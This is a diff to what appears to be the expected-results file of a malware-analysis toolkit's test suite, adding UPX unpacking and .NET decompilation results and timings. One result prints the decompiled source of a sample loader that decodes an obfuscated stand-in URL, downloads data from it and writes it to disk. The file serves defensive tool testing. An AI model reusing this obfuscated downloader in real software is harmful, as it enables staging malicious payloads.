@@ -2,6 +2,7 @@
  "pins": {
   "capa-rules": "6b46c92c64f39db55ac1c23eb485347a6ea1b58382df5e68e0cf23ab2c81a756",
   "capa-sigs": "2669facf67270571ca2b0609850b67bc3fbc329a2c502f572b85fb52219ae20f",
+  "ilspycmd": "ilspycmd: 11.3.0.10298 ICSharpCode.Decompiler: 11.3.0.10298",
   "package annotated-types": "0.8.0",
   "package anyio": "4.16.0",
   "package binary2strings": "0.1.13",
@@ -74,9 +75,10 @@
   "package xmltodict": "1.1.1",
   "package zstandard": "0.26.0",
   "python": "3.14.11",
-  "server.py": "e28f136df5e7b8742ac879576362149f798ab20ba4ede5d52c2d519c73acfc44"
+  "server.py": "568037a07d75cc2c804cdec4361b210db8f9f5ba1ac9a7a4cdc5f3a3c4afb05c",
+  "upx": "upx 5.3.1"
  },
- "reason": "lief reports embedded Authenticode signatures (#4668)",
+ "reason": "UPX 5.3.1 unpacks and repairs packed programs (#4631), ILSpy 11.3.0 reads .NET programs (#3564)",
  "results": {
   "capa elf-mips": {
    "state": "unsupported",
@@ -284,6 +286,140 @@
    "state": "unsupported",
    "summary": {
     "unsupported": "unsupported file format"
+   }
+  },
+  "dotnet dotnet": {
+   "state": "evidence",
+   "summary": {
+    "bundle_entry": null,
+    "methods_failed": 0,
+    "native_libraries": [
+     "kernel32.dll"
+    ],
+    "references": [
+     "System.Runtime 10.0.0.0",
+     "System.Net.WebClient 10.0.0.0"
+    ],
+    "references_total": 2,
+    "resources": [],
+    "resources_total": 0,
+    "source": "using System;\nusing System.Diagnostics;\nusing System.IO;\nusing System.Net;\nusing System.Reflection;\nusing System.Runtime.CompilerServices;\nusing System.Runtime.InteropServices;\nusing System.Text;\nusing System.Threading.Tasks;\n\n[assembly: CompilationRelaxations(8)]\n[assembly: RuntimeCompatibility(WrapNonExceptionThrows = true)]\n[assembly: Debuggable(DebuggableAttribute.DebuggingModes.IgnoreSymbolStoreSequencePoints)]\n[assembly: AssemblyVersion(\"0.0.0.0\")]\n[module: RefSafetyRules(11)]\nnamespace Control;\n\ninternal class Loader\n{\n\t[DllImport(\"kernel32.dll\")]\n\tprivate static extern nint GetConsoleWindow();\n\n\tprivate static string Decode(string t)\n\t{\n\t\tbyte[] array = Convert.FromBase64String(t);\n\t\tfor (int i = 0; i < array.Length; i++)\n\t\t{\n\t\t\tarray[i] ^= 32;\n\t\t}\n\t\treturn Encoding.ASCII.GetString(array);\n\t}\n\n\tprivate static byte[] Decode(byte[] b)\n\t{\n\t\tArray.Reverse(b);\n\t\treturn b;\n\t}\n\n\tprivate static async Task Run(string u)\n\t{\n\t\tFile.WriteAllBytes(\"control.bin\", Decode(await new WebClient().DownloadDataTaskAsync(u)));\n\t}\n\n\tprivate static void Main()\n\t{\n\t\tRun(Decode(\"SFRUUBoPD0VYQU1QTEUOSU5WQUxJRA==\")).Wait();\n\t}\n}\n",
+    "source_size": 1127,
+    "source_truncated": false,
+    "types": [
+     {
+      "kind": "class",
+      "name": "Control.Loader"
+     }
+    ],
+    "types_total": 1
+   }
+  },
+  "dotnet elf-mips": {
+   "state": "unsupported",
+   "summary": {
+    "unsupported": "not a .NET program"
+   }
+  },
+  "dotnet elf-x86_64": {
+   "state": "unsupported",
+   "summary": {
+    "unsupported": "not a .NET program"
+   }
+  },
+  "dotnet pe-x86_64": {
+   "state": "unsupported",
+   "summary": {
+    "unsupported": "not a .NET program"
+   }
+  },
+  "dotnet text": {
+   "state": "unsupported",
+   "summary": {
+    "unsupported": "not a .NET program"
+   }
+  },
+  "embedded elf-mips": {
+   "state": "empty",
+   "summary": {
+    "children": [],
+    "skipped": {}
+   }
+  },
+  "embedded elf-mips-upx": {
+   "state": "evidence",
+   "summary": {
+    "children": [
+     {
+      "kind": "elf",
+      "offset": 0,
+      "sha256": "b873baf2c60e4bec1255820dc8ce55e4db766d20d7ffd3cd542a314b9ef74d20",
+      "size": 16528,
+      "source": "unpacked:upx"
+     }
+    ],
+    "skipped": {},
+    "unpacking": {
+     "packer": "upx",
+     "reason": null,
+     "repaired": false,
+     "state": "unpacked"
+    }
+   }
+  },
+  "embedded elf-mips-upx-altered": {
+   "state": "evidence",
+   "summary": {
+    "children": [
+     {
+      "kind": "elf",
+      "offset": 0,
+      "sha256": "b873baf2c60e4bec1255820dc8ce55e4db766d20d7ffd3cd542a314b9ef74d20",
+      "size": 16528,
+      "source": "unpacked:upx"
+     }
+    ],
+    "skipped": {},
+    "unpacking": {
+     "packer": "upx",
+     "reason": null,
+     "repaired": true,
+     "state": "unpacked"
+    }
+   }
+  },
+  "embedded elf-mips-upx-cut": {
+   "state": "empty",
+   "summary": {
+    "children": [],
+    "skipped": {},
+    "unpacking": {
+     "packer": "upx",
+     "reason": "CantUnpackException: header corrupted 1",
+     "repaired": false,
+     "state": "failed"
+    }
+   }
+  },
+  "embedded elf-x86_64": {
+   "state": "empty",
+   "summary": {
+    "children": [],
+    "skipped": {}
+   }
+  },
+  "embedded pe-x86_64": {
+   "state": "empty",
+   "summary": {
+    "children": [],
+    "skipped": {}
+   }
+  },
+  "embedded text": {
+   "state": "empty",
+   "summary": {
+    "children": [],
+    "skipped": {}
    }
   },
   "floss elf-mips": {
@@ -1148,23 +1284,39 @@
  },
  "timing": {
   "capa": {
-   "cold": 17.726,
+   "cold": 22.114,
    "warm": [
-    5.852,
-    6.163,
-    6.995
+    6.208,
+    6.621,
+    6.685
+   ]
+  },
+  "dotnet": {
+   "cold": 0.157,
+   "warm": [
+    0.0,
+    0.0,
+    0.0
+   ]
+  },
+  "embedded": {
+   "cold": 0.175,
+   "warm": [
+    0.0,
+    0.0,
+    0.0
    ]
   },
   "floss": {
-   "cold": 7.484,
+   "cold": 9.929,
    "warm": [
-    6.805,
-    7.024,
-    8.669
+    7.186,
+    9.058,
+    9.427
    ]
   },
   "fuzzy": {
-   "cold": 0.004,
+   "cold": 0.005,
    "warm": [
     0.0,
     0.0,
